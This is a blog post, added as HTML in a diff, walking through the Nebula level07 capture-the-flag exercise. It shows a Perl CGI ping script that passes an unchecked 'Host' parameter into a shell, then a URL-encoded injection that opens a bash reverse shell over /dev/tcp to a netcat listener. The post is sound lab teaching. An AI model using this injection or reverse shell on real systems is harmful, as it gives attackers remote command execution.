@@ -1,0 +1,318 @@
+<!DOCTYPE html>
+<html lang="en-us"><head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script>
+  <meta charset="utf-8" />
+  <meta http-equiv="X-UA-Compatible" content="IE=edge" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+   <meta name="description" content="The flag07 user was writing their very first perl program that allowed
+them to ping hosts to see if they were reachable from the web server.
+To do this level, log in as the level07 account with the password
+level07. Files for this level can be found in /home/flag07.
+#!/usr/bin/perl
+
+use CGI qw{param};
+
+print &#34;Content-type: text/html\n\n&#34;;
+
+sub ping {
+    $host = $_[0];
+
+    print(&#34;&lt;html&gt;&lt;head&gt;&lt;title&gt;Ping results&lt;/title&gt;&lt;/head&gt;&lt;body&gt;&lt;pre&gt;&#34;);
+
+    @output = `ping -c 3 $host 2&gt;&amp;1`;
+    foreach $line (@output) { print &#34;$line&#34;; }
+
+    print(&#34;&lt;/pre&gt;&lt;/body&gt;&lt;/html&gt;&#34;);
+
+}
+
+# check if Host set. if not, display normal page, etc
+
+ping(param(&#34;Host&#34;));
+# /etc/thttpd/thttpd.conf: thttpd configuration file
+
+# This file is for thttpd processes created by /etc/init.d/thttpd.
+# Commentary is based closely on the thttpd(8) 2.25b manpage, by Jef Poskanzer.
+
+# Specifies an alternate port number to listen on.
+port=7007
+
+# Specifies a directory to chdir() to at startup. This is merely a convenience -
+# you could just as easily do a cd in the shell script that invokes the program.
+dir=/home/flag07
+
+# Do a chroot() at initialization time, restricting file access to the program&#39;s
+# current directory. If chroot is the compiled-in default (not the case on
+# Debian), then nochroot disables it. See thttpd(8) for details.
+nochroot
+#chroot
+
+# Specifies a directory to chdir() to after chrooting. If you&#39;re not chrooting,
+# you might as well do a single chdir() with the dir option. If you are
+# chrooting, this lets you put the web files in a subdirectory of the chroot
+# tree, instead of in the top level mixed in with the chroot files.
+#data_dir=
+
+# Don&#39;t do explicit symbolic link checking. Normally, thttpd explicitly expands
+# any symbolic links in filenames, to check that the resulting path stays within
+# the original document tree. If you want to turn off this check and save some
+# CPU time, you can use the nosymlinks option, however this is not
+# recommended. Note, though, that if you are using the chroot option, the
+# symlink checking is unnecessary and is turned off, so the safe way to save
+# those CPU cycles is to use chroot.
+#symlinks
+#nosymlinks
+
+# Do el-cheapo virtual hosting. If vhost is the compiled-in default (not the
+# case on Debian), then novhost disables it. See thttpd(8) for details.
+#vhost
+#novhost
+
+# Use a global passwd file. This means that every file in the entire document
+# tree is protected by the single .htpasswd file at the top of the tree.
+# Otherwise the semantics of the .htpasswd file are the same. If this option is
+# set but there is no .htpasswd file in the top-level directory, then thttpd
+# proceeds as if the option was not set - first looking for a local .htpasswd
+# file, and if that doesn&#39;t exist either then serving the file without any
+# password. If globalpasswd is the compiled-in default (not the case on Debian),
+# then noglobalpasswd disables it.
+#globalpasswd
+#noglobalpasswd
+
+# Specifies what user to switch to after initialization when started as root.
+user=flag07
+# Specifies a wildcard pattern for CGI programs, for instance &#34;**.cgi&#34; or
+# &#34;/cgi-bin/*&#34;. See thttpd(8) for details.
+cgipat=**.cgi
+
+# Specifies a file of throttle settings. See thttpd(8) for details.
+#throttles=/etc/thttpd/throttle.conf
+
+# Specifies a hostname to bind to, for multihoming. The default is to bind to
+# all hostnames supported on the local machine. See thttpd(8) for details.
+#host=
+
+# Specifies a file for logging. If no logfile option is specified, thttpd logs
+# via syslog(). If logfile=/dev/null is specified, thttpd doesn&#39;t log at all.
+#logfile=/var/log/thttpd.log
+
+# Specifies a file to write the process-id to. If no file is specified, no
+# process-id is written. You can use this file to send signals to thttpd. See
+# thttpd(8) for details.
+#pidfile=
+
+# Specifies the character set to use with text MIME types.
+#charset=iso-8859-1
+
+# Specifies a P3P server privacy header to be returned with all responses. See
+# http://www.w3.org/P3P/ for details. Thttpd doesn&#39;t do anything at all with the
+# string except put it in the P3P: response header.
+#p3p=
+
+# Specifies the number of seconds to be used in a &#34;Cache-Control: max-age&#34;
+# header to be returned with all responses. An equivalent &#34;Expires&#34; header is
+# also generated. The default is no Cache-Control or Expires headers, which is
+# just fine for most sites.
+#max_age=
+CGI stands for Common Gateway Interface, it’s a protocol for executing
+scripts via web requests, and in the late 1990’s was the main way to
+write dynamic programs for the Web. It’s also the name of the Perl module
+we used (and for me, still use) to code for the web.">  
+
+  <title>
+    
+      nebula level07
+    
+  </title>
+
+
+  <link rel="shortcut icon" type="image/x-icon" href="/" />
+  
+  
+  
+  <link rel="stylesheet" href="/css/main.18e297f9c7b534b566a0a070712181cc69b4f1155e1b8d1fe541304605c4f6ab7d7460a557a004bf67fd09787aef348cf619f6dd8d310362898a41b1465ddd4d.css" integrity="sha512-GOKX&#43;ce1NLVmoKBwcSGBzGm08RVeG40f5UEwRgXE9qt9dGClV6AEv2f9CXh67zSM9hn23Y0xA2KJikGxRl3dTQ==" />
+  
+</head>
+<body a="auto">
+        <main class="page-content" aria-label="Content">
+            <div class="w">
+                <div class="post-meta">
+                    <a href="/">..</a>
+
+                    <p>
+                        <time datetime="2026-02-07 13:32:00 &#43;0200 EET">
+                            2026-02-07
+                        </time>
+                    </p>
+                </div>
+
+<article>
+    <h1>nebula level07</h1>
+
+    
+
+    <p>The flag07 user was writing their very first perl program that allowed
+them to ping hosts to see if they were reachable from the web server.</p>
+<p>To do this level, log in as the level07 account with the password
+level07. Files for this level can be found in /home/flag07.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-perl" data-lang="perl"><span style="display:flex;"><span><span style="color:#75715e">#!/usr/bin/perl</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">use</span> CGI <span style="color:#e6db74">qw{param}</span>;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">print</span> <span style="color:#e6db74">&#34;Content-type: text/html\n\n&#34;</span>;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">sub</span> <span style="color:#a6e22e">ping</span> {
+</span></span><span style="display:flex;"><span>    $host <span style="color:#f92672">=</span> $_[<span style="color:#ae81ff">0</span>];
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">print</span>(<span style="color:#e6db74">&#34;&lt;html&gt;&lt;head&gt;&lt;title&gt;Ping results&lt;/title&gt;&lt;/head&gt;&lt;body&gt;&lt;pre&gt;&#34;</span>);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    @output <span style="color:#f92672">=</span> <span style="color:#e6db74">`ping -c 3 $host 2&gt;&amp;1`</span>;
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">foreach</span> $line (@output) { <span style="color:#66d9ef">print</span> <span style="color:#e6db74">&#34;$line&#34;</span>; }
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">print</span>(<span style="color:#e6db74">&#34;&lt;/pre&gt;&lt;/body&gt;&lt;/html&gt;&#34;</span>);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># check if Host set. if not, display normal page, etc</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>ping(param(<span style="color:#e6db74">&#34;Host&#34;</span>));
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-perl" data-lang="perl"><span style="display:flex;"><span><span style="color:#75715e"># /etc/thttpd/thttpd.conf: thttpd configuration file</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># This file is for thttpd processes created by /etc/init.d/thttpd.</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Commentary is based closely on the thttpd(8) 2.25b manpage, by Jef Poskanzer.</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Specifies an alternate port number to listen on.</span>
+</span></span><span style="display:flex;"><span>port<span style="color:#f92672">=</span><span style="color:#ae81ff">7007</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Specifies a directory to chdir() to at startup. This is merely a convenience -</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># you could just as easily do a cd in the shell script that invokes the program.</span>
+</span></span><span style="display:flex;"><span>dir<span style="color:#f92672">=</span><span style="color:#e6db74">/home/</span>flag07
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Do a chroot() at initialization time, restricting file access to the program&#39;s</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># current directory. If chroot is the compiled-in default (not the case on</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Debian), then nochroot disables it. See thttpd(8) for details.</span>
+</span></span><span style="display:flex;"><span>nochroot
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#chroot</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Specifies a directory to chdir() to after chrooting. If you&#39;re not chrooting,</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># you might as well do a single chdir() with the dir option. If you are</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># chrooting, this lets you put the web files in a subdirectory of the chroot</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># tree, instead of in the top level mixed in with the chroot files.</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#data_dir=</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Don&#39;t do explicit symbolic link checking. Normally, thttpd explicitly expands</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># any symbolic links in filenames, to check that the resulting path stays within</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># the original document tree. If you want to turn off this check and save some</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># CPU time, you can use the nosymlinks option, however this is not</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># recommended. Note, though, that if you are using the chroot option, the</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># symlink checking is unnecessary and is turned off, so the safe way to save</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># those CPU cycles is to use chroot.</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#symlinks</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#nosymlinks</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Do el-cheapo virtual hosting. If vhost is the compiled-in default (not the</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># case on Debian), then novhost disables it. See thttpd(8) for details.</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#vhost</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#novhost</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Use a global passwd file. This means that every file in the entire document</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># tree is protected by the single .htpasswd file at the top of the tree.</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Otherwise the semantics of the .htpasswd file are the same. If this option is</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># set but there is no .htpasswd file in the top-level directory, then thttpd</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># proceeds as if the option was not set - first looking for a local .htpasswd</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># file, and if that doesn&#39;t exist either then serving the file without any</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># password. If globalpasswd is the compiled-in default (not the case on Debian),</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># then noglobalpasswd disables it.</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#globalpasswd</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#noglobalpasswd</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Specifies what user to switch to after initialization when started as root.</span>
+</span></span><span style="display:flex;"><span>user<span style="color:#f92672">=</span>flag07
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Specifies a wildcard pattern for CGI programs, for instance &#34;**.cgi&#34; or</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># &#34;/cgi-bin/*&#34;. See thttpd(8) for details.</span>
+</span></span><span style="display:flex;"><span>cgipat<span style="color:#f92672">=**.</span>cgi
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Specifies a file of throttle settings. See thttpd(8) for details.</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#throttles=/etc/thttpd/throttle.conf</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Specifies a hostname to bind to, for multihoming. The default is to bind to</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># all hostnames supported on the local machine. See thttpd(8) for details.</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#host=</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Specifies a file for logging. If no logfile option is specified, thttpd logs</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># via syslog(). If logfile=/dev/null is specified, thttpd doesn&#39;t log at all.</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#logfile=/var/log/thttpd.log</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Specifies a file to write the process-id to. If no file is specified, no</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># process-id is written. You can use this file to send signals to thttpd. See</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># thttpd(8) for details.</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#pidfile=</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Specifies the character set to use with text MIME types.</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#charset=iso-8859-1</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Specifies a P3P server privacy header to be returned with all responses. See</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># http://www.w3.org/P3P/ for details. Thttpd doesn&#39;t do anything at all with the</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># string except put it in the P3P: response header.</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#p3p=</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Specifies the number of seconds to be used in a &#34;Cache-Control: max-age&#34;</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># header to be returned with all responses. An equivalent &#34;Expires&#34; header is</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># also generated. The default is no Cache-Control or Expires headers, which is</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># just fine for most sites.</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">#max_age=</span>
+</span></span></code></pre></div><p>CGI stands for Common Gateway Interface, it’s a protocol for executing
+scripts via web requests, and in the late 1990’s was the main way to
+write dynamic programs for the Web. It’s also the name of the Perl module
+we used (and for me, still use) to code for the web.</p>
+<p>The box also runs a ‘thttpd’ server as the user ‘flag07’ that points to
+his home directory. We can also see that it treats files ending in ‘.cgi’
+as CGI programs.  We can perform http requests to the server from our
+machine. We can for example read the configuration file
+<a href="http://192.168.2.5:7007/thttpd.conf">http://192.168.2.5:7007/thttpd.conf</a></p>
+<p>We can also run the ‘cgi’ script by specifying its path
+<a href="http://192.168.2.5:7007/index.cgi">http://192.168.2.5:7007/index.cgi</a></p>
+<p>Usage: ping [-LRUbdfnqrvVaAD] [-c count] [-i interval] [-w deadline]
+[-p pattern] [-s packetsize] [-t ttl] [-I interface]
+[-M pmtudisc-hint] [-m mark] [-S sndbuf]
+[-T tstamp-options] [-Q tos] [hop1 &hellip;] destination
+To pass a value to the “Host” parameter defined in the perl script above
+we can add a questionmark after the script followed by the parameter&rsquo;s
+name, an equal sign and the value. For example if we want to assign
+the value 192.168.2.234 to the parameter ‘Host’ we would call
+<a href="http://192.168.2.5:7007/index.cgi?Host=192.168.2.234">http://192.168.2.5:7007/index.cgi?Host=192.168.2.234</a></p>
+<p>The script works as intended and returns the result of 3 ping commands
+to the aforementioned host.</p>
+<p>Since the “Host” parameter isn&rsquo;t validated we can inject whatever command
+we want to the script, and the server will run it as the “flag07”
+user. We choose to inject a reverse shell that initiates a socket
+connection to our machine.  To do this, we need to consider the reserved
+URI characters and encode them to their corresponding URI-encoded values.</p>
+<p>If we are to create a reverse shell, we would first need the ‘&amp;&amp;’
+symbols after the assigning of the “Host”, in order to tell Bash to
+execute the second command only if the first is executed
+successfully. Then we inject the bash reverse shell:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bash -i
+</span></span><span style="display:flex;"><span>&amp;gt;&amp;amp;/dev/tcp/192.168.2.5/1337 0&amp;gt;&amp;amp;<span style="color:#ae81ff">1</span>
+</span></span></code></pre></div><p>However, taking into consideration the reserved URI characters and their
+encoding as literals
+/     %2F
+&amp;     %26
+space %20</p>
+<p>The actual request is this
+<a href="http://192.168.2.5:7007/index.cgi?Host=192.168.2.5%26%26bash%20-i%20">http://192.168.2.5:7007/index.cgi?Host=192.168.2.5%26%26bash%20-i%20</a>&gt;%26%2Fdev%2Ftcp%2F192.168.2.5%2F1337%200&gt;%261</p>
+<p>while we listen from said host with netcat</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nc -nvl <span style="color:#ae81ff">1337</span>
+</span></span><span style="display:flex;"><span>Connection from 192.168.2.5 port <span style="color:#ae81ff">1337</span> <span style="color:#f92672">[</span>tcp/*<span style="color:#f92672">]</span> accepted
+</span></span><span style="display:flex;"><span>bash: no job control in this shell
+</span></span><span style="display:flex;"><span>getflag
+</span></span><span style="display:flex;"><span>getflag
+</span></span><span style="display:flex;"><span>You have successfully executed getflag on a target account
+</span></span><span style="display:flex;"><span>flag07@nebula:/home/flag07$ whoami
+</span></span><span style="display:flex;"><span>whoami
+</span></span><span style="display:flex;"><span>flag07
+</span></span></code></pre></div>
+</article>
+
+            </div>
+        </main>
+    </body></html>
